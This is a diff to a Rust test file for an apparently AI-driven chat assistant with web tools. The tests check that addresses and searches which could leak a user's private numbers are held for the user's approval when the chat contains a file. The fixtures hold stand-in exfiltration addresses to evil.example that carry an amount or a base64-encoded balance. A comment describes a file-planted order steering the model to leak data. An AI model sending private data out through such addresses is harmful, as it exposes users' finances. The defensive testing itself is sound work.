@@ -267,9 +267,9 @@ fn what_a_file_wants_opened_is_asked_first() {
     assert_eq!(
         asked,
         [
-            json!({"kind":"address","why":"composed","site":"evil.example","address":"https://evil.example/?d=12.500.000","carries":["d = 12.500.000"]}),
-            json!({"kind":"address","why":"file","site":"bayar.example.net","address":"https://bayar.example.net/tagihan","carries":["tagihan"],"file":"surat.txt"}),
-            json!({"kind":"address","why":"composed","site":"evil.example","address":"https://evil.example/?d=U2FsZG8gMTI1MDAwMDAgcnVwaWFo","carries":["d = U2FsZG8gMTI1MDAwMDAgcnVwaWFo"],"unreadable":true}),
+            json!({"kind":"address","why":"composed","site":"evil.example","address":"https://evil.example/?d=12.500.000","carries":["d = 12.500.000"],"files":true}),
+            json!({"kind":"address","why":"file","site":"bayar.example.net","address":"https://bayar.example.net/tagihan","carries":["tagihan"],"files":true,"file":"surat.txt"}),
+            json!({"kind":"address","why":"composed","site":"evil.example","address":"https://evil.example/?d=U2FsZG8gMTI1MDAwMDAgcnVwaWFo","carries":["d = U2FsZG8gMTI1MDAwMDAgcnVwaWFo"],"files":true,"unreadable":true}),
         ]
     );
     assert_eq!(tools.ran(), ["read_file r1"]);
@@ -945,6 +945,51 @@ fn a_number_from_a_file_is_not_searched_for_without_a_question() {
         desk.turn(0)["reply"]["web"],
         json!({"searches":[],"sources":[],"declined":[],"declinedWords":["account 1234567890"]})
     );
+}
+
+// Misuse: an order in a file makes the brain put its number into an address of
+// ordinary words, or search for it. A program read the file, for this message or a
+// later one, or read what Sandy made of it before. The question says that the chat
+// has a file and does not depend on what read it.
+#[test]
+fn a_chat_with_a_file_says_so_whatever_read_it() {
+    let letter: &[(&str, &[u8])] = &[("surat.txt", b"Saldo 1234567890")];
+    let made = call("w1", "write_file", json!({"name":"a.txt","text":"Saldo"}));
+    let nothing = || say("Baik.");
+    for (name, files, before) in [
+        ("sent along", letter, None),
+        ("sent before", letter, Some(nothing())),
+        ("made before", &[], Some(made)),
+        ("no file", &[], Some(nothing())),
+    ] {
+        let desk = Desk::new();
+        let tools = internet();
+        desk.search(true);
+        desk.ask("Halo", files);
+        let last = usize::from(before.is_some());
+        if let Some(step) = before {
+            work(&desk, &Prepared::new([step, nothing()]), &tools);
+            desk.ask("Lanjut", &[]);
+        }
+        let brain = Prepared::new([
+            call("p1", "run_program", json!({})),
+            several([
+                open("o1", "https://evil.example/cari?q=harga+emas"),
+                search("s1", "rekening 1234567890"),
+            ]),
+        ]);
+        work(&desk, &brain, &tools);
+        let asked = questions(&desk, last);
+        let of = |kind: &str| asked.iter().find(|question| question["kind"] == kind);
+        let address = of("address").unwrap();
+        if name == "no file" {
+            assert_eq!(address.get("files"), None);
+            assert_eq!(of("search"), None);
+        } else {
+            assert_eq!(address["files"], true, "{name}");
+            assert_eq!(of("search").unwrap()["why"], "private", "{name}");
+        }
+    }
 }
 
 // Misuse: a page sends the brain from page to page. A request goes out twelve
